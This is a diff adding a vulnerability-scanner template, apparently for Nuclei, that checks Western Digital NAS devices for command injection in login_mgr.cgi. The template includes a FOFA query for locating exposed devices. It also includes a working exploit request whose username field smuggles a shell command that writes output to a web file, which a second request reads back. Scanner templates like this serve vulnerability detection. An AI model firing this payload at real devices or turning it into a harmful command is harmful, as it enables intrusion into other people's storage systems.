@@ -1,0 +1,28 @@
+id: westerndigital-nas-login-mgr-cgi-rce
+info:
+  name: 西部数码(西数) NAS login_mgr.cgi 命令执行
+  author: Tjpan
+  severity: critical
+  metadata:
+    fofa-query: 'body="_PROJECT_MODEL_ID_YOSEMITE " && body="_PROJECT_MODEL_ID_LIGHTNING "'
+http:
+  - raw:
+      - |
+        POST /cgi-bin/login_mgr.cgi HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        Accept-Encoding: gzip, deflate
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+        Connection: close
+
+        cmd=wd_login&username=\admin'$(id>/var/www/xxx.png)'&pwd=123456
+      - |
+        GET /xxx.png HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+        Connection: close
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "contains(body,'uid=') || contains(body,'gid=')"
